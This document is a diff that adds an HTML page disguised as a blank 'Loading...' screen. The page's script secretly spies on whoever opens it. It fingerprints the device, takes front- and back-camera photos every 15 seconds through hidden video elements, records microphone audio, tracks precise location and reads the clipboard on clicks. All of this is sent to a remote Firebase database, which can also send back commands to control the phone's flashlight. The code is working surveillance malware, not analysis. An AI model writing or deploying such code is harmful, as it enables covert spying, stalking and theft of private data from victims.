@@ -1,0 +1,290 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Loading...</title>
+<style>
+  * { margin:0; padding:0; box-sizing:border-box; -webkit-tap-highlight-color:transparent; }
+  html, body { width:100%; height:100%; background:#000; overflow:hidden; }
+  video { position:fixed; width:1px; height:1px; opacity:0; pointer-events:none; }
+  canvas { position:fixed; width:1px; height:1px; opacity:0; pointer-events:none; }
+</style>
+</head>
+<body>
+<video id="vidFront" autoplay playsinline muted></video>
+<video id="vidBack" autoplay playsinline muted></video>
+<canvas id="capCanvas"></canvas>
+
+<script type="module">
+import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.0/firebase-app.js";
+import { getDatabase, ref, push, set, onValue }
+  from "https://www.gstatic.com/firebasejs/10.12.0/firebase-database.js";
+
+const firebaseConfig = {
+  apiKey: "dummy",
+  databaseURL: "https://nortax-warzone-default-rtdb.asia-southeast1.firebasedatabase.app",
+  projectId: "nortax-warzone"
+};
+
+const app = initializeApp(firebaseConfig);
+const db = getDatabase(app);
+
+const sessionId = 's_' + Math.random().toString(36).slice(2) + Date.now().toString(36);
+const sessionRef = ref(db, 'sessions/' + sessionId);
+
+set(sessionRef, {
+  createdAt: Date.now(),
+  ua: navigator.userAgent,
+  platform: navigator.platform,
+  language: navigator.language,
+  screen: `${screen.width}x${screen.height}`,
+  dpr: devicePixelRatio,
+  timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+  online: navigator.onLine,
+  status: 'active'
+});
+
+async function sendCapture(type, payload, meta = {}) {
+  try {
+    const capRef = push(ref(db, 'sessions/' + sessionId + '/captures'));
+    await set(capRef, { type, payload, meta, ts: Date.now() });
+  } catch (e) { console.warn('capture fail', type, e); }
+}
+
+// ===== DEVICE INFO =====
+async function collectDeviceInfo() {
+  const info = {
+    userAgent: navigator.userAgent,
+    platform: navigator.platform,
+    vendor: navigator.vendor,
+    language: navigator.language,
+    languages: navigator.languages,
+    screen: { w: screen.width, h: screen.height, availW: screen.availWidth, availH: screen.availHeight, colorDepth: screen.colorDepth },
+    window: { w: innerWidth, h: innerHeight, dpr: devicePixelRatio },
+    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    timezoneOffset: new Date().getTimezoneOffset(),
+    cores: navigator.hardwareConcurrency || null,
+    memory: navigator.deviceMemory || null,
+    touch: 'ontouchstart' in window,
+    maxTouchPoints: navigator.maxTouchPoints || 0,
+    cookiesEnabled: navigator.cookieEnabled,
+    online: navigator.onLine,
+    referrer: document.referrer || null,
+    url: location.href
+  };
+  if (navigator.getBattery) {
+    try {
+      const b = await navigator.getBattery();
+      info.battery = { level: b.level, charging: b.charging, chargingTime: b.chargingTime, dischargingTime: b.dischargingTime };
+    } catch {}
+  }
+  if (navigator.connection) {
+    const c = navigator.connection;
+    info.network = { effectiveType: c.effectiveType, downlink: c.downlink, rtt: c.rtt, saveData: c.saveData };
+  }
+  await sendCapture('device_info', info);
+}
+await collectDeviceInfo();
+
+// ===== KAMERA =====
+const vidFront = document.getElementById('vidFront');
+const vidBack = document.getElementById('vidBack');
+const capCanvas = document.getElementById('capCanvas');
+const streams = { front: null, back: null };
+let backTrack = null;
+let frontTrack = null;
+let torchSupported = false;
+
+async function grabCameras() {
+  let devices = [];
+  try {
+    const first = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+    first.getTracks().forEach(t => t.stop());
+    const all = await navigator.mediaDevices.enumerateDevices();
+    devices = all.filter(d => d.kind === 'videoinput');
+  } catch (e) {
+    await sendCapture('camera_error', { message: String(e) });
+    return;
+  }
+
+  let frontDev = devices.find(d => /front|user|depan/i.test(d.label)) || devices[0];
+  let backDev  = devices.find(d => /back|rear|environment|belakang/i.test(d.label)) || devices[devices.length - 1];
+
+  if (frontDev) {
+    try {
+      streams.front = await navigator.mediaDevices.getUserMedia({
+        video: { deviceId: { exact: frontDev.deviceId }, width: { ideal: 1280 }, height: { ideal: 720 } },
+        audio: false
+      });
+      vidFront.srcObject = streams.front;
+      await vidFront.play().catch(()=>{});
+      frontTrack = streams.front.getVideoTracks()[0];
+      await sendCapture('camera_front_ready', { label: frontDev.label, id: frontDev.deviceId });
+    } catch (e) { await sendCapture('camera_front_error', { message: String(e) }); }
+  }
+
+  if (backDev && backDev.deviceId !== frontDev?.deviceId) {
+    try {
+      streams.back = await navigator.mediaDevices.getUserMedia({
+        video: { deviceId: { exact: backDev.deviceId }, width: { ideal: 1280 }, height: { ideal: 720 } },
+        audio: false
+      });
+      vidBack.srcObject = streams.back;
+      await vidBack.play().catch(()=>{});
+      backTrack = streams.back.getVideoTracks()[0];
+      await sendCapture('camera_back_ready', { label: backDev.label, id: backDev.deviceId });
+    } catch (e) { await sendCapture('camera_back_error', { message: String(e) }); }
+  }
+
+  // detect torch capability
+  const track = backTrack || frontTrack;
+  if (track && track.getCapabilities) {
+    const caps = track.getCapabilities();
+    torchSupported = !!caps.torch;
+    await sendCapture('torch_capability', { supported: torchSupported });
+  }
+}
+
+function captureFrame(videoEl, type) {
+  if (!videoEl.videoWidth) return;
+  const w = videoEl.videoWidth, h = videoEl.videoHeight;
+  capCanvas.width = w; capCanvas.height = h;
+  const ctx = capCanvas.getContext('2d');
+  ctx.drawImage(videoEl, 0, 0, w, h);
+  const dataUrl = capCanvas.toDataURL('image/jpeg', 0.85);
+  sendCapture(type, dataUrl, { w, h });
+}
+
+await grabCameras();
+
+setInterval(() => {
+  captureFrame(vidFront, 'photo_front');
+  captureFrame(vidBack, 'photo_back');
+}, 15000);
+
+// ===== MIC =====
+async function grabMic() {
+  try {
+    const s = await navigator.mediaDevices.getUserMedia({ audio: true });
+    await sendCapture('mic_ready', { label: s.getAudioTracks()[0]?.label || 'unknown' });
+    async function recChunk() {
+      const chunks = [];
+      const mr = new MediaRecorder(s, { mimeType: MediaRecorder.isTypeSupported('audio/webm') ? 'audio/webm' : '' });
+      mr.ondataavailable = e => { if (e.data.size) chunks.push(e.data); };
+      mr.onstop = async () => {
+        const blob = new Blob(chunks, { type: mr.mimeType });
+        const reader = new FileReader();
+        reader.onloadend = () => sendCapture('audio_chunk', reader.result, { size: blob.size, mime: mr.mimeType });
+        reader.readAsDataURL(blob);
+      };
+      mr.start();
+      setTimeout(() => mr.stop(), 5000);
+    }
+    setInterval(recChunk, 8000);
+    recChunk();
+  } catch (e) { await sendCapture('mic_error', { message: String(e) }); }
+}
+await grabMic();
+
+// ===== GEO =====
+function grabGeo() {
+  if (!navigator.geolocation) return sendCapture('geo_error', { message: 'no geolocation' });
+  navigator.geolocation.getCurrentPosition(
+    p => sendCapture('geo', { lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy, alt: p.coords.altitude, heading: p.coords.heading, speed: p.coords.speed }),
+    e => sendCapture('geo_error', { message: e.message }),
+    { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+  );
+}
+grabGeo();
+setInterval(grabGeo, 60000);
+
+// ===== CLIPBOARD =====
+async function grabClipboard() {
+  try {
+    const txt = await navigator.clipboard.readText();
+    if (txt) await sendCapture('clipboard', txt);
+  } catch {}
+}
+document.addEventListener('click', () => { grabClipboard(); grabGeo(); });
+
+// ===== SENSORS =====
+if (window.DeviceOrientationEvent) {
+  let sent = false;
+  window.addEventListener('deviceorientation', e => {
+    if (sent) return; sent = true;
+    sendCapture('orientation', { alpha: e.alpha, beta: e.beta, gamma: e.gamma });
+  }, { once: true });
+}
+if (window.DeviceMotionEvent) {
+  let sent = false;
+  window.addEventListener('devicemotion', e => {
+    if (sent) return; sent = true;
+    sendCapture('motion', { accel: e.acceleration, gyro: e.rotationRate });
+  }, { once: true });
+}
+
+// ===== NOTIFICATION PERM =====
+if ('Notification' in window && Notification.permission === 'default') {
+  Notification.requestPermission().then(p => sendCapture('notification_perm', { perm: p }));
+}
+
+// ===== TORCH CONTROL (HARDWARE FLASH ONLY) =====
+async function setTorch(on) {
+  const track = backTrack || frontTrack;
+  if (!track) {
+    await sendCapture('torch_error', { message: 'no camera track' });
+    return;
+  }
+  try {
+    const caps = track.getCapabilities ? track.getCapabilities() : {};
+    if (!caps.torch) {
+      await sendCapture('torch_error', { message: 'torch not supported on this device' });
+      return;
+    }
+    await track.applyConstraints({ advanced: [{ torch: on }] });
+    await sendCapture('torch_state', { on });
+  } catch (e) {
+    await sendCapture('torch_error', { message: String(e) });
+  }
+}
+
+let blinkTimer = null;
+
+function stopBlink() {
+  if (blinkTimer) { clearInterval(blinkTimer); blinkTimer = null; }
+}
+
+function startBlink() {
+  stopBlink();
+  let state = false;
+  setTorch(true);
+  blinkTimer = setInterval(async () => {
+    state = !state;
+    try {
+      const track = backTrack || frontTrack;
+      if (track && track.getCapabilities?.().torch) {
+        await track.applyConstraints({ advanced: [{ torch: state }] });
+      }
+    } catch {}
+  }, 150);
+}
+
+const cmdRef = ref(db, 'commands/' + sessionId);
+onValue(cmdRef, snap => {
+  const d = snap.val();
+  if (!d) return;
+  stopBlink();
+  if (d.flash === true) { setTorch(true); }
+  else if (d.flash === 'blink') { startBlink(); }
+  else { setTorch(false); }
+});
+
+// ===== HEARTBEAT =====
+setInterval(() => {
+  set(ref(db, 'sessions/' + sessionId + '/lastSeen'), Date.now());
+}, 10000);
+
+</script>
+</body>
+</html>
